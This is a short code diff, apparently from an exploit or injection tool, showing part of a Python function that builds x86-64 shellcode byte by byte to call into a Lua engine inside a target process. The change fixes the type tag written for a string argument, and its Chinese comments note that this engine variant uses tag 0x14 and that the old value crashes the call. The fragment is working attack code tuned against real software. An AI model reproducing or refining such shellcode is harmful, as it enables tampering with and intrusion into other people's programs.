@@ -315,7 +315,7 @@ def build_shellcode_v4(code_page):
     mode_str = len(sc)
     sc += b'\x48\x8b\x4e\x18'                            # mov rcx, [rsi+0x18]     TString*（call --str 预写 code page 数据区）
     sc += b'\x48\x89\x4a\x18'                            # mov [rdx+0x18], rcx     arg1.value
-    sc += b'\x48\xc7\x42\x20\x04\x00\x00\x00'            # mov qword [rdx+0x20], 4 arg1.tt = string
+    sc += b'\x48\xc7\x42\x20\x14\x00\x00\x00'            # mov qword [rdx+0x20], 0x14 arg1.tt = string（本变体 collectable str rawtt=0x14，pbread 全局键实测；写 4 会被 luaL_checkstring 拒 → longjmp 炸哨兵）
     sc += b'\x48\xc7\x42\x30\x00\x00\x00\x00'            # mov qword [rdx+0x30], 0 arg2.value = nil
     sc += b'\x48\xc7\x42\x38\x00\x00\x00\x00'            # mov qword [rdx+0x38], 0 arg2.tt = nil
     sc += b'\x48\x8d\x4a\x30'                            # lea rcx, [rdx+0x30]     1 参调用
